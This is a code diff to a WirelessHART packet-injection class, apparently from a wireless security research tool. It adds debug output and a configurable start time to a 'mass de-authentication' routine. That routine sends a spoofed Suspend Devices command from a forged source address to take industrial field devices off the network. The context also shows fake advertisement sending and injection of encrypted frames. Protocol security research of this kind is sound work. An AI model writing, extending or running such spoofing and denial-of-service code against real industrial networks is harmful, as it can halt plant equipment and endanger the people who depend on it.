@@ -154,7 +154,8 @@ class Injector(Dot15d4Injector):
         
         security_sub_layer.nonce = 0x0
         packet = dot15d4_fcs / dot15d4_data / data_link_layer / network_layer / security_sub_layer / transport_layer
-        
+        print("<><> CipherPacket: <><>")
+        packet.show()
         enciphered, nwk_mic = manager.encrypt(bytes(transport_layer), manager.generateAuth(packet))
         
         security_sub_layer.nwk_mic = int.from_bytes(nwk_mic)
@@ -168,6 +169,7 @@ class Injector(Dot15d4Injector):
         final_packet = dot15d4_fcs / dot15d4_data / data_link_layer / network_layer / security_sub_layer / enciphered
 
         self.send_in_slot(final_packet, asn_to_send, wait_offset=wait_offset)
+        print("<><> Encrypted packet <><>")
         return final_packet
 
     def send_fake_advertisement(
@@ -296,14 +298,16 @@ class Injector(Dot15d4Injector):
             link_type=LinkType.BROADCAST, link_options=LinkOptions.RECEIVE, force_next_sf=False
         )
 
-    def mass_de_authetication_packet(self, dst: int, duration: int, wait_before_suspend: int = 1000, graph: int = 0x0001, src: int = 0x0001):
-        current_asn = self.network.asn if (self.network is not None and self.network.asn is not None) else 0
-        est_asn = current_asn + 200
+    def mass_de_authetication_packet(self, dst: int, duration: int, wait_before_suspend: int = 1000, graph: int = 0x0001, src: int = 0x0001, start_suspend:int=None):
+        if start_suspend is None:
+            current_asn = self.network.asn if (self.network is not None and self.network.asn is not None) else 0
+            est_asn = current_asn + 200
+            start_suspend = est_asn + wait_before_suspend
         
         cmd = WirelessHart_Command_Request_Hdr(command_number=972, len=10) / \
               WirelessHart_Suspend_Devices_Request(
-                  asn_suspend=est_asn + wait_before_suspend,
-                  asn_resume=est_asn + wait_before_suspend + duration
+                  asn_suspend=start_suspend,
+                  asn_resume=start_suspend + duration
               )
         return self._send_wihart_frame(
             dst=dst, commands=[cmd], spoofed_src=src, graph=graph,
